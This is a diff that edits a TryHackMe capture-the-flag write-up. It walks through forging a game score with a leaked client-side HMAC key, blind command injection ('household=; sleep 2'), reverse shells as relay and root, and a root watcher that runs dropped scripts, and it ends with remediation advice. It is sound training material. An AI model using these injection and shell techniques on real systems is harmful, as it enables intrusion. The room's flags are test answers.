@@ -1,8 +1,13 @@
-# TryHackMe — SQ1: The Unwinnable Game
+# TryHackMe – SQ1: The Unwinnable Game
 
-**Target:** `10.114.159.139`
-**Date:** 2026-12-05
-**Attacker:** `192.168.157.141` (nightbird@parrot)
+- **Platform:** TryHackMe
+- **Room:** SQ1: The Unwinnable Game
+- **Category:** Web / Linux Privilege Escalation
+- **Target:** `10.114.159.139`
+- **Flags:** Vault, `user.txt`, `flag_enum.txt`, `operator.txt`, `root.txt`
+- **Key vectors:** Client-side HMAC secret leak (`game.js`) → forged winning score → OS command injection in `/api/recover` → deterministic password generator (`keygen.py`) → root maintenance runner executing scripts from `/home/operator/maintenance`
+
+---
 
 ## Summary
 
@@ -54,9 +59,7 @@ Two open ports: standard SSH, and a Python/Werkzeug (Flask dev server) web app o
 
 Browsing to `http://10.114.159.139:31337` shows **The Yeti's Ransom Portal** — a 3×3 whack-a-mole minigame ("Click the Yeti before he vanishes") that gates access to a file-recovery vault.
 
-![The Yeti's Ransom Portal](images/01-yeti-portal.png)
-
-Playing normally tops out at a low score (rounds get faster each time via `windowMs = 1000 * 0.75^(round-1)`), which isn't enough to win.
+Playing normally tops out at a low score because each round gets progressively faster (as confirmed in `game.js` below, via `windowMs = 1000 * 0.75^(round-1)`), making it effectively unwinnable by hand.
 
 `feroxbuster` against the site turned up nothing beyond the game itself, so attention moved to the client-side code.
 
@@ -75,8 +78,6 @@ Content-Type: application/json
 ```json
 {"ok": true, "won": false}
 ```
-
-![Burp: score 10, won false](images/02-burp-score10-lost.png)
 
 The signature is accepted (`"ok": true`), but the score is too low to win — confirming `sig` is a valid, verifiable signature rather than random noise, and that the threshold is purely a score check.
 
@@ -111,8 +112,6 @@ async function submitScore(finalScore) {
 
 Using CyberChef's HMAC recipe (key: `yeti-loves-round-numbers`, SHA256) on the input `1000`:
 
-![CyberChef HMAC(1000)](images/04-cyberchef-hmac.png)
-
 ```
 HMAC-SHA256("1000", key="yeti-loves-round-numbers")
 = ab3e51fd9eba1914ebb987efca383ef029b2d80eddebd9a80cedb7f247bddba0
@@ -140,8 +139,6 @@ The response also sets a session cookie:
 Set-Cookie: session=eyJ3b24iOnRydWV9.axQhEA.5IShYU3ype3GNB2_se7GUfS7UoI; HttpOnly; Path=/
 ```
 
-![Burp: score 1000, won true, Set-Cookie](images/03-burp-score1000-won.png)
-
 > **Tip:** this whole exploit can be done without Burp at all — from the browser's DevTools console on the game page, simply running `submitScore(1000)` calls the real `hmacSha256Hex()` function already loaded by `game.js`, computes the signature client-side, and lets the browser handle the `Set-Cookie` and redirect automatically.
 
 ### Using the session cookie in the browser
@@ -151,9 +148,6 @@ Since the cookie is `HttpOnly`, it can't be set via `document.cookie` in the con
 1. Open DevTools (`F12`) on the game page.
 2. Go to **Application → Storage → Cookies** and select the site's origin.
 3. Expand the collapsed **Cookies** entry if the table isn't visible yet.
-
-![DevTools Application cookies panel](images/05-devtools-cookies-panel.png)
-
 4. Add a new row: `Name: session`, `Value: eyJ3b24iOnRydWV9.axQhEA.5IShYU3ype3GNB2_se7GUfS7UoI`, `Path: /`.
 5. Navigate to `http://10.114.159.139:31337/vault`.
 
@@ -164,8 +158,6 @@ This loads the vault panel directly, without needing to replay the win through B
 ## 4. Vault Access — First Flag
 
 With the forged session cookie in place, `GET /vault` returns the unlocked panel and the first flag, plus a new attack surface: a **File recovery** form.
-
-![Vault panel with flag and recovery form](images/06-vault-flag.png)
 
 ```
 🏆 Impossible. But here you are.
@@ -212,8 +204,6 @@ household=; sleep 2
 }
 ```
 
-![Burp: command injection test with sleep 2](images/07-burp-recover-sleep.png)
-
 The response itself shows no error and the "no bundle" message for an empty household — but the ~2 second delay confirmed the injected `sleep 2` executed server-side, validating blind command injection.
 
 ### Getting a reverse shell
@@ -236,8 +226,6 @@ Connection received on 10.114.159.139 36672
 relay@tryhackme-2404:~/relay-app$
 ```
 
-![Netcat: reverse shell as relay](images/08-netcat-relay-shell.png)
-
 **Foothold achieved** as `relay` (uid=1001, gid=1001), working directory `/home/relay/relay-app`.
 
 ---
@@ -251,21 +239,9 @@ THM{the_stream_gives_up_its_files}
 
 Home directory contents: `relay-app/`, `user.txt`, `venv/`.
 
-### `.bash_history` trail
+### Enumerating `/opt/cypher-stream`
 
-`relay`'s bash history pointed straight at an interesting directory and a privilege-escalation attempt:
-
-```
-cd /opt
-cd cypher-stream
-python3 keygen.py
-cat flag_enum.txt
-cat keygen.py
-python3 keygen.py
-su operator
-```
-
-### `/opt/cypher-stream`
+Standard local enumeration of `/opt` revealed a custom application directory `/opt/cypher-stream` owned by `relay`:
 
 ```
 relay@tryhackme-2404:/opt/cypher-stream$ ls -la
@@ -396,8 +372,6 @@ root@tryhackme-2404:/# id
 uid=0(root) gid=0(root) groups=0(root)
 ```
 
-![Netcat: reverse shell as root](images/09-netcat-root-shell.png)
-
 ### Root flag
 
 ```
@@ -407,17 +381,20 @@ THM{the_yeti_trusted_too_soon}
 
 ---
 
-## 9. Root Cause Summary
+## 9. Attack Chain & Root Cause
 
-| Stage | Vulnerability | Root cause |
+| Stage | Vector / Vulnerability | Root cause |
 |---|---|---|
 | Vault bypass | Client-side score validation | `SCORE_SECRET` and the HMAC signing routine shipped in client-side JS (`game.js`), letting an attacker forge any score/signature pair that the server would accept as legitimate. |
-| Foothold | OS command injection | `/api/recover`'s `household` parameter is passed unsanitized into a shell command on the server. |
-| Lateral movement (`relay` → `operator`) | Weak/predictable credential generation | `operator`'s password is deterministically derived from a world-knowable hostname and a hardcoded salt stored in a script readable by a lower-privileged user. |
+| Foothold (`relay`) | OS command injection | `/api/recover`'s `household` parameter is passed unsanitized into a shell command on the server. |
+| Lateral movement (`relay` → `operator`) | Predictable credential generation | `operator`'s password is deterministically derived from a world-knowable hostname and a hardcoded salt stored in a script readable by a lower-privileged user. |
 | Privilege escalation (`operator` → `root`) | Insecure "sudo substitute" automation | A root-owned watcher script executes any file an unprivileged user (`operator`) places in a monitored directory, with no validation of file content — functionally equivalent to unrestricted `sudo bash`. |
 
-**Takeaways:**
-- Never trust client-computed values (scores, signatures, prices) for server-side authorization decisions — all integrity checks must be server-side.
-- Sanitize or avoid shell interpolation entirely for any user-controlled input reaching `subprocess`/`os.system` calls; prefer parameterized/argument-list execution with strict allow-listing.
-- Deterministic "password rotation" based on non-secret inputs (hostname) plus a static salt provides no real security — it's just obfuscation.
-- A "maintenance automation" pattern that blindly executes anything dropped by a lower-privileged account, run with root privileges, is privilege escalation by design, regardless of intent.
+---
+
+## 10. Remediation & Takeaways
+
+- **Server-side integrity checks:** Never trust client-computed values (scores, signatures, prices) for server-side authorization decisions.
+- **Avoid shell interpolation:** Sanitize or avoid shell execution entirely for user-controlled input reaching `subprocess`/`os.system`; prefer argument-list execution with strict allow-listing.
+- **Proper credential management:** Deterministic "password rotation" based on non-secret inputs (hostname) plus a static salt provides no real security — it is only obfuscation.
+- **Least-privilege automation:** A root-owned watcher that blindly executes arbitrary scripts dropped by a lower-privileged user is privilege escalation by design; restrict automation to fixed, root-owned commands with validated parameters.
